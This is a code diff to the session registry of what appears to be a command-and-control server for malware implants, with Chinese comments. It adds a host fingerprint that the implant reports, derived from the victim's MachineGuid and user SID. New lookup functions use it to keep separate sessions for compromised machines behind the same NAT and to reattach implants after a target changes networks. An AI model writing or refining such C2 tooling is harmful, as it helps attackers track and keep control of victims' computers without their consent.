@@ -43,6 +43,16 @@ class Session:
         # 两台算出的名字一模一样，光靠 id 无法区分，必须再拌上来源 IP
         # （见 Registry.by_alias）。TCP 用不上这个字段，留空。
         self.alias = ""
+        # 主机指纹（16 字节 hex），由植入体在握手 HELLO 里上报。
+        #
+        # 这一列存在的唯一理由是「同一个 NAT 出口后面的两台机器」。IP 相同、
+        # build_id 相同、hostname 要等 REGISTER 才报——握手阶段服务端手里
+        # 什么都没有，只能把两条连接并成一条，然后两台机器来回抢通道。
+        # host_uid 由 MachineGuid + 用户 SID 派生，同机稳定、跨机不同，
+        # 是握手阶段唯一能拿到的区分依据。
+        #
+        # 老载荷（v2 协议）不上报，这里留空串，所有判断自动退回按 IP 分。
+        self.host_uid = ""
         self.first_seen = now_ms()
         self.last_seen = now_ms()
         self.sleep = 5
@@ -92,6 +102,7 @@ class Session:
             "username": self.username, "os": self.os, "arch": self.arch,
             "pid": self.pid, "ip": self.ip, "transport": self.transport,
             "parent_id": self.parent_id, "alias": self.alias,
+            "host_uid": self.host_uid,
  "first_seen": self.first_seen,
             "last_seen": self.last_seen, "sleep": self.sleep, "jitter": self.jitter,
             "alive": self.alive, "meta": self.meta,
@@ -145,8 +156,8 @@ class Registry:
         with self._lock:
             return self._sessions.get(sid)
 
-    def by_build(self, build_id, ip=None):
-        """按 build_id 找会话，同 build 有多条时优先同 IP，其次取最新的。
+    def by_build(self, build_id, ip=None, host_uid=None):
+        """按 build_id 找会话，同 build 有多条时按 host_uid → IP → 最新 逐级收窄。
 
         为什么不能返回第一条，同一个 payload 反复重连（网络抖动、目标机
         休眠唤醒）时，早期版本会为每次重连新建 Session，旧的就变成僵尸。
@@ -159,16 +170,66 @@ class Registry:
         重连时会命中另一台的会话，随后的 REGISTER 身份比对判成「不同机器」，
         又给它开第三条会话，控制台里同一台机器越堆越多。IP 是握手阶段唯一
         能提前拿到的区分依据，先按它把最常见的重连场景锁回原会话。
+
+        host_uid 优先于 IP，且不因为「IP 对不上」就放弃匹配：目标机换网
+        （WiFi 切 4G、笔记本从公司带回家里）时 IP 天天变，host_uid 不变，
+        这时按 IP 找必然落空，只能靠 host_uid 认回自己。反过来，IP 相同
+        而 host_uid 不同说明是同 NAT 后面的另一台机器，必须另开一条。
+
+        传进来的 host_uid 为空（v2 老载荷）时整个 host_uid 环节跳过，
+        行为与加这个参数之前完全一致。
         """
         with self._lock:
             cands = [s for s in self._sessions.values() if s.build_id == build_id]
         if not cands:
             return None
+        if host_uid:
+            same_host = [s for s in cands if s.host_uid == host_uid]
+            if same_host:
+                return max(same_host, key=lambda s: s.last_seen or 0)
+            # 表里有 host_uid 却都对不上 → 这台是新机器。
+            # 不能退回去按 IP 猜：同 NAT 下 IP 一定撞，猜中的是别人。
+            # 但表里可能全是没报 host_uid 的老记录（服务刚重启、记录从
+            # DB 装回来的那一瞬间），那种情况下没有可比性，继续往下走。
+            if any(s.host_uid for s in cands):
+                return None
         if ip:
             same = [s for s in cands if s.ip == ip]
             if same:
                 cands = same
         return max(cands, key=lambda s: s.last_seen or 0)
+
+    def by_host(self, host_uid, ip=None, build_id=None):
+        """按 host_uid 找会话，可选再用 build_id / IP 收窄。
+
+        HTTP / DNS 的握手是独立请求，by_alias 只能拿「名字 + IP」区分，
+        而同一个 NAT 后面两台机器这两样都撞。host_uid 是握手 body 里
+        唯一不撞的东西，所以建会话之前先按它找一遍。
+
+        build_id 必须一起校验，不能省。同一台机器先后跑过两个不同 build
+        （换了载荷、改了配置重新打包）时，host_uid 完全相同而 build_id
+        不同——只按 host_uid 匹配会把新载荷的握手挂到旧 build 的会话上：
+        旧会话的 alias 是旧 build 派生的名字，新载荷按新名字查询永远
+        匹配不上，表现是「握手成功、上线成功，之后每一条命令都超时」，
+        而面板上那台机器看着还是绿的。
+
+        表里没有 host_uid 列的历史记录（v2 载荷留下的）不参与匹配，
+        直接返回 None 让调用方退回 by_alias，老载荷行为不变。
+        """
+        if not host_uid:
+            return None
+        with self._lock:
+            hits = [s for s in self._sessions.values() if s.host_uid == host_uid]
+        if build_id:
+            hits = [s for s in hits if s.build_id == build_id]
+        if not hits:
+            return None
+        if ip:
+            same = [s for s in hits if s.ip == ip]
+            if same:
+                hits = same
+        hits.sort(key=lambda s: (not s.alive, -(s.last_seen or 0)))
+        return hits[0]
 
     def by_alias(self, alias, ip):
         """按「植入体自报的会话名 + 来源 IP」找会话，找不到返回 None。
@@ -221,9 +282,15 @@ class Registry:
         old = sess.id
         new = ""
         if sess.transport in ("http", "https", "dns") and sess.build_id and sess.ip:
-            from ..common.protocol import session_id_for_ip
+            from ..common.protocol import session_id_for_host, session_id_for_ip
             try:
-                new = session_id_for_ip(bytes.fromhex(sess.build_id), sess.ip)
+                bid = bytes.fromhex(sess.build_id)
+                # 有 host_uid 就用它派生。同一个 NAT 后面的两台机器 IP 相同，
+                # session_id_for_ip 会算出同一个名字，第二条会话建不出来。
+                if sess.host_uid:
+                    new = session_id_for_host(bid, bytes.fromhex(sess.host_uid))
+                else:
+                    new = session_id_for_ip(bid, sess.ip)
             except ValueError:
                 new = ""
             if new == old:
